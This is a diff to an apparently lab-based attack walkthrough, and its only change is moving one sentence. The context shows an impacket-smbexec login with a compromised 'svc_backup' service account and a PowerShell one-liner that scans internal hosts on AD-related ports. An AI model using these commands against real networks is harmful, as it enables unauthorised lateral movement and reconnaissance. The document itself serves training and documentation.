@@ -251,11 +251,11 @@ After establishing persistence via the `svc_backup` account (Scenario 2), the ad
 ```bash
 impacket-smbexec WIN10-1/svc_backup:<password>@192.168.10.100
 ```
+To avoid `Test-NetConnection` stalling on filtered ports, the scan uses a 200ms timeout on 5 core enterprise ports (`88, 135, 389, 445, 8000`)
 
 ```powershell
 powershell -c "foreach($ip in '192.168.10.10','192.168.10.101'){foreach($p in 88,135,389,445,8000){$c=New-Object Net.Sockets.TcpClient;if($c.BeginConnect($ip,$p,$null,$null).AsyncWaitHandle.WaitOne(200,$false) -and $c.Connected){$ip+':'+$p};$c.Close()}}"
 ```
-To avoid `Test-NetConnection` stalling on filtered ports, the scan uses a 200ms timeout on 5 core enterprise ports (`88, 135, 389, 445, 8000`)
 
 <img src="screenshots/s4-01-kali-internal-scan.png" alt="Internal PowerShell port scan from Kali via smbexec" width="100%">
 
